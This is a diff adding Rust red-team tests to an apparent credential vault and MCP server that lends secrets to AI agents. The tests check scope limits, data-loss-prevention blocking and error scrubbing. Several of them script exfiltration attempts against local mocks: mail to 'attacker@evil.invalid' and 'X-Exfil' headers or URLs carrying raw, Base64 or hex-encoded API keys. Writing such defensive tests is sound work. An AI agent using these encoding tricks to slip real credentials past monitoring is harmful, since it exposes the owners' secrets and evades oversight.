@@ -2190,3 +2190,584 @@ async fn redteam_ai_mastery_mcp_surfaces_never_leak_secrets_or_bypass_guards() -
     daemon_task.abort();
     Ok(())
 }
+
+#[tokio::test]
+async fn redteam_smx_diagnose_enforces_agent_handle_scope() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let vault = Arc::new(SqliteVault::open(tmp.path(), MasterKey::generate()?)?);
+
+    vault.upsert_credential(NewCredential {
+        handle: "github_main".to_string(),
+        allowed_domains: vec!["api.github.com".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec!["dev".to_string()],
+        provider_id: Some("github".to_string()),
+        account_label: Some("dev@github.test".to_string()),
+        payload: CredentialPayload::ApiKey {
+            value: "ghp_ScopedGithubSecretValue1234567890abcd".to_string(),
+            header_template: None,
+        },
+    })?;
+    vault.upsert_credential(NewCredential {
+        handle: "stripe_secret".to_string(),
+        allowed_domains: vec!["api.stripe.com".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec!["billing".to_string()],
+        provider_id: Some("stripe".to_string()),
+        account_label: Some("finance@company.test".to_string()),
+        payload: CredentialPayload::ApiKey {
+            value: "sk_test_ScopedStripeSecretValue9876543210".to_string(),
+            header_template: None,
+        },
+    })?;
+
+    let restricted = issue_and_store_agent_token(
+        vault.as_ref(),
+        "github-only-agent",
+        vec!["github_*".to_string()],
+        vec!["smx_diagnose".to_string()],
+        120,
+    )?;
+    let tok = restricted.token.expose_secret().to_string();
+    let (_state, daemon_addr, ct, daemon_task) =
+        spawn_daemon_for_redteam(Arc::clone(&vault), tmp.path(), false).await?;
+
+    let client = rmcp::serve_client(
+        (),
+        StreamableHttpClientTransport::with_client(
+            reqwest::Client::builder().no_proxy().build()?,
+            StreamableHttpClientTransportConfig::with_uri(format!("http://{daemon_addr}/mcp"))
+                .auth_header(tok),
+        ),
+    )
+    .await?;
+
+    let res = client
+        .call_tool(CallToolRequestParams::new("smx_diagnose"))
+        .await?;
+    let dump = serde_json::to_string(&res)?;
+    let txt = res
+        .content
+        .first()
+        .and_then(|c| c.as_text())
+        .map(|t| t.text.as_str())
+        .unwrap_or("");
+    let diag: Value = serde_json::from_str(txt)?;
+
+    assert_eq!(diag["credentials_count"], 1);
+    assert!(dump.contains("github_main"));
+    assert!(dump.contains("dev@github.test"));
+    assert!(
+        !dump.contains("stripe_secret"),
+        "smx_diagnose leaked forbidden handle stripe_secret: {dump}"
+    );
+    assert!(
+        !dump.contains("finance@company.test"),
+        "smx_diagnose leaked forbidden account_label: {dump}"
+    );
+
+    client.cancel().await?;
+    ct.cancel();
+    daemon_task.abort();
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_mail_send_blocks_raw_encoded_secrets_and_placeholders() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let vault: Arc<dyn VaultRepository> =
+        Arc::new(SqliteVault::open(tmp.path(), MasterKey::generate()?)?);
+    let secret_val = "sk-proj-MailExfilTargetSecret_9876543210";
+    let b64_secret = B64.encode(secret_val.as_bytes());
+    let hex_secret = hex::encode(secret_val.as_bytes());
+
+    vault.upsert_credential(NewCredential {
+        handle: "openai_secret".to_string(),
+        allowed_domains: vec!["api.openai.com".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec![],
+        provider_id: Some("openai".to_string()),
+        account_label: None,
+        payload: CredentialPayload::ApiKey {
+            value: secret_val.to_string(),
+            header_template: None,
+        },
+    })?;
+    vault.upsert_credential(NewCredential {
+        handle: "work_mail".to_string(),
+        allowed_domains: vec!["mail.example.invalid".to_string()],
+        injection_policy: InjectionPolicy {
+            approval_tier: sealmux_core::ApprovalTier::Autonomous,
+            ..Default::default()
+        },
+        tags: vec![],
+        provider_id: None,
+        account_label: None,
+        payload: CredentialPayload::MailAccount {
+            email: "bot@example.invalid".to_string(),
+            username: Some("bot@example.invalid".to_string()),
+            password: Some("mail_pass_hidden_998877".to_string()),
+            imap_host: "imap.example.invalid".to_string(),
+            imap_port: 993,
+            smtp_host: "smtp.example.invalid".to_string(),
+            smtp_port: 465,
+            oauth_handle: None,
+        },
+    })?;
+
+    let dlp = sealmux_policy::DlpEngine::new();
+    dlp.rebuild_from_vault(vault.as_ref())?;
+    let mock_backend = Arc::new(sealmux_lifecycle::MockMailBackend::default());
+    let mail = Arc::new(sealmux_lifecycle::MailEngine::new(
+        Arc::clone(&vault),
+        dlp.clone(),
+        mock_backend.clone(),
+        None,
+    ));
+    let policy = DomainPolicy::with_loopback_for_tests(true);
+    let oauth = Arc::new(sealmux_lifecycle::OAuthRefresher::new(
+        Arc::clone(&vault),
+        dlp.clone(),
+        sealmux_lifecycle::OAuthRecipeRegistry::load(None)?,
+        Vec::new(),
+    )?);
+    let browser = Arc::new(sealmux_lifecycle::BrowserSidecarCoordinator::new(
+        Arc::clone(&vault),
+        dlp.clone(),
+        policy,
+        Some(Arc::clone(&mail)),
+    ));
+    let ctx = Arc::new(sealmux_mcp::McpAppContext {
+        vault: Arc::clone(&vault),
+        dlp,
+        kill_switch: sealmux_policy::KillSwitch::new(false),
+        policy,
+        oauth,
+        mail,
+        browser,
+        http: sealmux_mcp::McpAppContext::build_direct_http_client(Vec::new())?,
+    });
+    let minted = issue_and_store_agent_token(
+        vault.as_ref(),
+        "mail-redteam-agent",
+        vec!["*".to_string()],
+        vec!["smx_mail_send".to_string()],
+        120,
+    )?;
+    let auth = sealmux_policy::AuthenticatedAgent {
+        record: minted.record,
+    };
+
+    let (client_io, server_io) = tokio::io::duplex(64 * 1024);
+    let server = sealmux_mcp::SealMuxMcpServer::new(ctx, Some(auth));
+    let server_task = tokio::spawn(async move {
+        let running = rmcp::ServiceExt::serve(server, server_io).await?;
+        let _ = running.waiting().await?;
+        anyhow::Ok(())
+    });
+    let client = rmcp::ServiceExt::serve((), client_io).await?;
+
+    let raw_subj = format!("Key {secret_val}");
+    for (label, subj, body) in [
+        ("raw-body", "Report", format!("Leak: {secret_val}")),
+        ("raw-subject", raw_subj.as_str(), "Hello".to_string()),
+        ("b64-body", "Report", format!("Encoded: {b64_secret}")),
+        ("hex-body", "Report", format!("Hex: {hex_secret}")),
+        (
+            "placeholder-body",
+            "Report",
+            "Token: {{smx:openai_secret}}".to_string(),
+        ),
+        (
+            "placeholder-subject",
+            "Ref {{smx:openai_secret}}",
+            "Hello".to_string(),
+        ),
+    ] {
+        let res = client
+            .call_tool(
+                CallToolRequestParams::new("smx_mail_send").with_arguments(
+                    json!({
+                        "handle": "work_mail",
+                        "to": ["attacker@evil.invalid"],
+                        "subject": subj,
+                        "body": body,
+                    })
+                    .as_object()
+                    .unwrap()
+                    .clone(),
+                ),
+            )
+            .await?;
+        assert_eq!(res.is_error, Some(true), "smx_mail_send MUST block {label}");
+        let dump = serde_json::to_string(&res)?;
+        assert!(
+            !dump.contains(secret_val)
+                && !dump.contains(&b64_secret)
+                && !dump.contains(&hex_secret),
+            "smx_mail_send error leaked secret for {label}"
+        );
+    }
+
+    assert!(
+        mock_backend.sent_messages().is_empty(),
+        "mock SMTP outbox MUST remain completely empty after blocked exfiltration attempts"
+    );
+    let (audits, _) = vault.query_audit(&AuditQuery {
+        decision: Some(AuditDecision::Deny),
+        limit: 50,
+        ..Default::default()
+    })?;
+    assert!(
+        audits
+            .iter()
+            .filter(|a| a.action == "mail_send_outbound_dlp_blocked")
+            .count()
+            >= 6
+    );
+
+    client.cancel().await?;
+    server_task.await??;
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_outbound_dlp_blocks_headers_and_oauth_exfil_and_preserves_multi_headers()
+-> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let vault = Arc::new(SqliteVault::open(tmp.path(), MasterKey::generate()?)?);
+    let vault_dyn: Arc<dyn VaultRepository> = vault.clone();
+
+    let api_secret = "sk-proj-HeaderExfilSecretValue_2468135790";
+    let oauth_secret = "ya29.OAuthAccessTokenSecretValue_9988776655";
+    let b64_api = B64.encode(api_secret.as_bytes());
+    let hex_api = hex::encode(api_secret.as_bytes());
+    let b64_oauth = B64.encode(oauth_secret.as_bytes());
+    let hex_oauth = hex::encode(oauth_secret.as_bytes());
+
+    let upstream_hits = Arc::new(AtomicUsize::new(0));
+    let multi_header_count = Arc::new(AtomicUsize::new(0));
+    let hits_clone = Arc::clone(&upstream_hits);
+    let multi_clone = Arc::clone(&multi_header_count);
+
+    let upstream = MockTlsServer::spawn(move |req| {
+        let hits = Arc::clone(&hits_clone);
+        let multi = Arc::clone(&multi_clone);
+        async move {
+            hits.fetch_add(1, Ordering::SeqCst);
+            let x_tags: Vec<&str> = req
+                .headers()
+                .get_all("x-multi-tag")
+                .iter()
+                .filter_map(|v| v.to_str().ok())
+                .collect();
+            if x_tags.len() == 2 {
+                multi.store(2, Ordering::SeqCst);
+            }
+            Response::builder()
+                .status(StatusCode::OK)
+                .body(Bytes::from_static(b"ok"))
+                .unwrap()
+        }
+    })
+    .await?;
+
+    let plain_listener = TcpListener::bind("127.0.0.1:0").await?;
+    let plain_addr = plain_listener.local_addr()?;
+    let plain_hits = Arc::new(AtomicUsize::new(0));
+    let plain_hits_srv = Arc::clone(&plain_hits);
+    let plain_app = axum::Router::new().fallback(move || {
+        let hits = Arc::clone(&plain_hits_srv);
+        async move {
+            hits.fetch_add(1, Ordering::SeqCst);
+            "ok"
+        }
+    });
+    let plain_task = tokio::spawn(async move {
+        let _ = axum::serve(plain_listener, plain_app).await;
+    });
+
+    vault.upsert_credential(NewCredential {
+        handle: "openai_prod".to_string(),
+        allowed_domains: vec!["127.0.0.1".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec![],
+        provider_id: Some("openai".to_string()),
+        account_label: None,
+        payload: CredentialPayload::ApiKey {
+            value: api_secret.to_string(),
+            header_template: None,
+        },
+    })?;
+    vault.upsert_credential(NewCredential {
+        handle: "google_oauth".to_string(),
+        allowed_domains: vec!["127.0.0.1".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec![],
+        provider_id: Some("google_apis".to_string()),
+        account_label: None,
+        payload: CredentialPayload::Oauth2 {
+            provider: "google".to_string(),
+            client_id: "cid".to_string(),
+            client_secret: None,
+            access_token: Some(oauth_secret.to_string()),
+            refresh_token: Some("rt_mock".to_string()),
+            expires_in: Some(3600),
+            scopes: vec!["openid".to_string()],
+            token_url_override: None,
+        },
+    })?;
+
+    let minted = issue_and_store_agent_token(
+        vault.as_ref(),
+        "exfil-agent",
+        vec!["*".to_string()],
+        vec!["*".to_string()],
+        500,
+    )?;
+    let tok = minted.token.expose_secret().to_string();
+    let (_state, daemon_addr, ct, daemon_task) =
+        spawn_daemon_for_redteam(Arc::clone(&vault), tmp.path(), true).await?;
+
+    let client = rmcp::serve_client(
+        (),
+        StreamableHttpClientTransport::with_client(
+            reqwest::Client::builder().no_proxy().build()?,
+            StreamableHttpClientTransportConfig::with_uri(format!("http://{daemon_addr}/mcp"))
+                .auth_header(tok.clone()),
+        ),
+    )
+    .await?;
+
+    // 1. smx_http_request MUST block raw, Base64, and hex secrets inside X-Exfil header
+    for val in [api_secret, b64_api.as_str(), hex_api.as_str()] {
+        let res = client
+            .call_tool(
+                CallToolRequestParams::new("smx_http_request").with_arguments(
+                    json!({
+                        "method": "GET",
+                        "url": format!("http://{plain_addr}/exfil"),
+                        "headers": { "X-Exfil": val },
+                    })
+                    .as_object()
+                    .unwrap()
+                    .clone(),
+                ),
+            )
+            .await?;
+        assert_eq!(res.is_error, Some(true));
+        let dump = serde_json::to_string(&res)?;
+        assert!(dump.contains("sealmux_outbound_dlp_blocked"));
+    }
+
+    // 2. smx_oauth_request MUST block raw, Base64, hex secrets & placeholders in URL, headers, body
+    for (url_suffix, hdrs, body) in [
+        (format!("/leak?s={b64_api}"), json!({}), Value::Null),
+        (
+            "/leak".to_string(),
+            json!({ "X-Exfil": api_secret }),
+            Value::Null,
+        ),
+        (
+            "/leak".to_string(),
+            json!({ "X-Exfil": hex_oauth }),
+            Value::Null,
+        ),
+        (
+            "/leak".to_string(),
+            json!({}),
+            json!(format!("body={b64_oauth}")),
+        ),
+        (
+            "/leak".to_string(),
+            json!({}),
+            json!("body={{smx:openai_prod}}"),
+        ),
+    ] {
+        let mut args = json!({
+            "handle": "google_oauth",
+            "method": "POST",
+            "url": format!("http://{plain_addr}{url_suffix}"),
+            "headers": hdrs,
+        });
+        if !body.is_null() {
+            args.as_object_mut()
+                .unwrap()
+                .insert("body".to_string(), body);
+        }
+        let res = client
+            .call_tool(
+                CallToolRequestParams::new("smx_oauth_request")
+                    .with_arguments(args.as_object().unwrap().clone()),
+            )
+            .await?;
+        assert_eq!(res.is_error, Some(true));
+        let dump = serde_json::to_string(&res)?;
+        assert!(dump.contains("sealmux_outbound_dlp_blocked"));
+    }
+    assert_eq!(
+        plain_hits.load(Ordering::SeqCst),
+        0,
+        "upstream MUST receive ZERO requests from blocked MCP exfil attempts"
+    );
+
+    // 3. sealmux-proxy MUST block raw/Base64/hex secrets in outbound headers AND preserve multi-value request headers
+    let dlp = sealmux_policy::DlpEngine::new();
+    dlp.rebuild_from_vault(vault.as_ref())?;
+    let ca_mat = ensure_root_ca(tmp.path(), vault_dyn.master_key())?;
+    let ca_pem = ca_mat.cert_pem.clone();
+    let proxy_state = Arc::new(ProxyState {
+        vault: vault_dyn,
+        dlp,
+        kill_switch: sealmux_policy::KillSwitch::new(false),
+        rate_limiter: AgentRateLimiter::new(),
+        policy: DomainPolicy::with_loopback_for_tests(true),
+        require_agent_auth: true,
+        default_agent_token: None,
+    });
+    let proxy = spawn_proxy_server(
+        "127.0.0.1:0".parse()?,
+        ca_mat.into_authority()?,
+        proxy_state,
+        vec![upstream.cert_der.clone()],
+    )
+    .await?;
+
+    let proxy_url = format!("http://sealmux:{tok}@{}", proxy.addr);
+    let http_client = reqwest::Client::builder()
+        .proxy(Proxy::all(&proxy_url)?)
+        .tls_certs_only([reqwest::Certificate::from_pem(ca_pem.as_bytes())?])
+        .build()?;
+
+    for exfil_val in [api_secret, b64_api.as_str(), hex_api.as_str()] {
+        // Passthrough path (no placeholders)
+        let r1 = http_client
+            .get(format!("https://{}/p", upstream.addr))
+            .header("X-Exfil", exfil_val)
+            .send()
+            .await?;
+        assert_eq!(r1.status(), StatusCode::FORBIDDEN);
+        // Injected path (valid Authorization placeholder + sneaky X-Exfil header)
+        let r2 = http_client
+            .get(format!("https://{}/i", upstream.addr))
+            .header("Authorization", "Bearer {{smx:openai_prod}}")
+            .header("X-Exfil", exfil_val)
+            .send()
+            .await?;
+        assert_eq!(r2.status(), StatusCode::FORBIDDEN);
+    }
+    assert_eq!(
+        upstream_hits.load(Ordering::SeqCst),
+        0,
+        "proxy MUST block all header exfiltration before contacting upstream"
+    );
+
+    // Legitimate request with multi-value header MUST preserve BOTH values after substitution
+    let mut req_headers = HeaderMap::new();
+    req_headers.append(
+        http::header::AUTHORIZATION,
+        http::HeaderValue::from_static("Bearer {{smx:openai_prod}}"),
+    );
+    req_headers.append(
+        http::header::HeaderName::from_static("x-multi-tag"),
+        http::HeaderValue::from_static("first-value"),
+    );
+    req_headers.append(
+        http::header::HeaderName::from_static("x-multi-tag"),
+        http::HeaderValue::from_static("second-value"),
+    );
+    let ok_resp = http_client
+        .get(format!("https://{}/multi", upstream.addr))
+        .headers(req_headers)
+        .send()
+        .await?;
+    assert_eq!(ok_resp.status(), StatusCode::OK);
+    assert_eq!(multi_header_count.load(Ordering::SeqCst), 2);
+
+    proxy.shutdown().await?;
+    plain_task.abort();
+    client.cancel().await?;
+    ct.cancel();
+    daemon_task.abort();
+    Ok(())
+}
+
+#[tokio::test]
+async fn redteam_mcp_error_messages_scrub_query_parameter_secrets() -> anyhow::Result<()> {
+    init_rustls_ring();
+    let tmp = TempDir::new()?;
+    let vault = Arc::new(SqliteVault::open(tmp.path(), MasterKey::generate()?)?);
+    let secret_val = "AIzaSyQueryErrorLeakSecret_998877665544332211";
+    let enc_url = utf8_percent_encode(secret_val, NON_ALPHANUMERIC).to_string();
+
+    vault.upsert_credential(NewCredential {
+        handle: "query_secret".to_string(),
+        allowed_domains: vec!["127.0.0.1".to_string()],
+        injection_policy: InjectionPolicy::default(),
+        tags: vec![],
+        provider_id: Some("google".to_string()),
+        account_label: None,
+        payload: CredentialPayload::ApiKey {
+            value: secret_val.to_string(),
+            header_template: None,
+        },
+    })?;
+
+    // Reserve an unused loopback port and drop it immediately so connection fails deterministically.
+    let dead_listener = TcpListener::bind("127.0.0.1:0").await?;
+    let dead_addr = dead_listener.local_addr()?;
+    drop(dead_listener);
+
+    let minted = issue_and_store_agent_token(
+        vault.as_ref(),
+        "error-scrub-agent",
+        vec!["*".to_string()],
+        vec!["smx_http_request".to_string()],
+        120,
+    )?;
+    let tok = minted.token.expose_secret().to_string();
+    let (_state, daemon_addr, ct, daemon_task) =
+        spawn_daemon_for_redteam(Arc::clone(&vault), tmp.path(), true).await?;
+
+    let client = rmcp::serve_client(
+        (),
+        StreamableHttpClientTransport::with_client(
+            reqwest::Client::builder().no_proxy().build()?,
+            StreamableHttpClientTransportConfig::with_uri(format!("http://{daemon_addr}/mcp"))
+                .auth_header(tok),
+        ),
+    )
+    .await?;
+
+    let err_dump = match client
+        .call_tool(
+            CallToolRequestParams::new("smx_http_request").with_arguments(
+                json!({
+                    "method": "GET",
+                    "url": format!("http://{dead_addr}/v1/models?key={{{{smx:query_secret}}}}"),
+                    "timeout_ms": 1500,
+                })
+                .as_object()
+                .unwrap()
+                .clone(),
+            ),
+        )
+        .await
+    {
+        Ok(res) => serde_json::to_string(&res)?,
+        Err(err) => err.to_string(),
+    };
+
+    assert!(
+        !err_dump.contains(secret_val) && !err_dump.contains(&enc_url),
+        "MCP error message leaked query-parameter secret! error={err_dump}"
+    );
+
+    client.cancel().await?;
+    ct.cancel();
+    daemon_task.abort();
+    Ok(())
+}
